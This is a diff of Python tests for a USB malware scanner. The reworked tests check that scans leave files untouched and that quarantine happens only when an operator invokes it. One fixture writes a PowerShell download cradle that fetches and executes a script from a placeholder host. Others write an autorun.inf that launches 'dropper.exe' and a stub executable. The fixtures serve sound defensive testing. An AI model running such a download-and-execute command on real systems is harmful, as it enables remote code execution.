@@ -1,16 +1,23 @@
 from pathlib import Path
 from threading import Event, Thread
+from uuid import UUID
 
 import httpx
 
 from usb_analyzer.core.database import EventStore
 from usb_analyzer.core.events import DeviceEvent, EventSeverity
+from usb_analyzer.policy.enforcement import MockDeviceBlocker
+from usb_analyzer.policy.engine import PolicyEngine
+from usb_analyzer.policy.models import PolicyMode
+from usb_analyzer.policy.store import WhitelistStore
+from usb_analyzer.storage_scanner.quarantine import QuarantineVault
 from usb_analyzer.storage_scanner.scanner import (
     FLAG_RISKY_EXTENSION,
     FileFinding,
     ScanResult,
 )
 from usb_analyzer.storage_scanner.service import StorageScanService
+from usb_analyzer.storage_scanner.signatures import SignatureEngine
 
 
 class CollectingEventSink:
@@ -162,10 +169,93 @@ def test_scan_service_runs_scan_outside_calling_thread() -> None:
     assert event_sink.events[-1].event_type == "scan.completed"
 
 
-def test_storage_scan_service_deletes_malware_file(tmp_path: Path) -> None:
-    # Create a simulated infected USB volume
+def test_storage_scan_service_never_deletes_malware_files_and_supports_explicit_quarantine(
+    tmp_path: Path,
+) -> None:
+    usb_root = tmp_path / "usb_drive"
+    usb_root.mkdir()
+
+    # Use custom signature string + real YARA rules + benign action=allow file
+    ps_dropper = usb_root / "cradle.ps1"
+    ps_bytes = b"Invoke-Expression (New-Object Net.WebClient).DownloadString('http://example.invalid/x.ps1')"
+    ps_dropper.write_bytes(ps_bytes)
+
+    autorun_file = usb_root / "autorun.inf"
+    autorun_bytes = b"[AutoRun]\r\nopen=dropper.exe\r\n"
+    autorun_file.write_bytes(autorun_bytes)
+
+    risky_exe = usb_root / "dropper.exe"
+    risky_bytes = b"MZ" + b"\x00" * 100
+    risky_exe.write_bytes(risky_bytes)
+
+    benign_cfg = usb_root / "config.ini"
+    benign_bytes = b"[policy]\naction = allow\naction = run\n"
+    benign_cfg.write_bytes(benign_bytes)
+
+    # 1. ENFORCE mode scan MUST remain strictly read-only (zero automatic .unlink)
+    sink_enforce = CollectingEventSink()
+    blocker_enforce = MockDeviceBlocker()
+    engine_enforce = PolicyEngine(
+        store=WhitelistStore(tmp_path / "enforce.db"),
+        blocker=blocker_enforce,
+        mode=PolicyMode.ENFORCE,
+    )
+    with StorageScanService(sink_enforce, policy_engine=engine_enforce, max_workers=1) as service:
+        service.schedule("USBSTOR\\DISK\\ENFORCE_TEST", str(usb_root))
+
+    # Every file must remain untouched byte-for-byte on disk
+    assert ps_dropper.read_bytes() == ps_bytes
+    assert autorun_file.read_bytes() == autorun_bytes
+    assert risky_exe.read_bytes() == risky_bytes
+    assert benign_cfg.read_bytes() == benign_bytes
+
+    completed = next(e for e in sink_enforce.events if e.event_type == "scan.completed")
+    assert completed.severity is EventSeverity.CRITICAL
+    assert completed.details["verdict"] == "DANGER"
+    assert completed.details["deleted_threats"] == []
+    assert completed.details["quarantined_threats"] == []
+    assert set(completed.details["containment_recommended"]) >= {"autorun.inf", "cradle.ps1"}
+    assert "config.ini" not in completed.details["containment_recommended"]
+    UUID(completed.details["scan_id"])
+    assert completed.details["rule_set_version"] == SignatureEngine().rule_set_version
+    assert "USBSTOR\\DISK\\ENFORCE_TEST" in blocker_enforce.blocked_devices
+
+    # 2. AUDIT_ONLY mode scan MUST neither delete files nor block ports
+    sink_audit = CollectingEventSink()
+    blocker_audit = MockDeviceBlocker()
+    engine_audit = PolicyEngine(
+        store=WhitelistStore(tmp_path / "audit.db"),
+        blocker=blocker_audit,
+        mode=PolicyMode.AUDIT_ONLY,
+    )
+    with StorageScanService(sink_audit, policy_engine=engine_audit, max_workers=1) as service:
+        service.schedule("USBSTOR\\DISK\\AUDIT_TEST", str(usb_root))
+
+    assert ps_dropper.read_bytes() == ps_bytes
+    assert autorun_file.read_bytes() == autorun_bytes
+    assert blocker_audit.blocked_devices == []
+    assert not any(e.event_type == "device.blocked" for e in sink_audit.events)
+
+    # 3. Containment happens ONLY when explicitly invoked via QuarantineVault
+    vault = QuarantineVault(tmp_path / "vault", tmp_path / "vault.db")
+    record = vault.quarantine_file(
+        ps_dropper,
+        allowed_roots=[usb_root],
+        device_id="USBSTOR\\DISK\\ENFORCE_TEST",
+        reason="Operator approved containment",
+        classification="confirmed_malicious",
+        policy_mode=PolicyMode.ENFORCE,
+    )
+    assert not ps_dropper.exists()
+    assert Path(record.quarantine_path).is_file()
+    assert autorun_file.read_bytes() == autorun_bytes
+    assert benign_cfg.read_bytes() == benign_bytes
+
+
+def test_storage_scan_service_mock_eicar_result_remains_non_destructive(tmp_path: Path) -> None:
     malware_file = tmp_path / "eicar.com"
-    malware_file.write_bytes(b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*")
+    simulated_bytes = b"SIMULATED_EICAR_ARTIFACT_FOR_READ_ONLY_SERVICE_TEST"
+    malware_file.write_bytes(simulated_bytes)
 
     event_sink = CollectingEventSink()
     result = ScanResult(
@@ -173,9 +263,11 @@ def test_storage_scan_service_deletes_malware_file(tmp_path: Path) -> None:
         files=[
             FileFinding(
                 path="eicar.com",
-                size=malware_file.stat().st_size,
+                size=len(simulated_bytes),
                 sha256="275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f",
                 flags=("eicar_test_file",),
+                classification="confirmed_malicious",
+                confidence="high",
             )
         ],
     )
@@ -183,13 +275,15 @@ def test_storage_scan_service_deletes_malware_file(tmp_path: Path) -> None:
     with StorageScanService(event_sink, scanner=lambda root: result) as service:
         service.schedule("usb:test_drive", str(tmp_path))
 
-    # The file must be deleted from the disk automatically
-    assert not malware_file.exists()
-    completed = [e for e in event_sink.events if e.event_type == "scan.completed"][0]
+    assert malware_file.exists()
+    assert malware_file.read_bytes() == simulated_bytes
+    completed = next(e for e in event_sink.events if e.event_type == "scan.completed")
     assert completed.severity is EventSeverity.CRITICAL
     assert completed.details["verdict"] == "DANGER"
-    assert "deleted" in completed.details["action_taken"].lower()
-    assert "eicar.com" in completed.details["deleted_threats"]
+    assert completed.details["deleted_threats"] == []
+    assert completed.details["quarantined_threats"] == []
+    assert completed.details["containment_recommended"] == ["eicar.com"]
+    assert "deleted" not in completed.details["action_taken"].lower()
 
 
 def test_storage_scan_service_detects_newly_introduced_nested_file(tmp_path: Path) -> None:
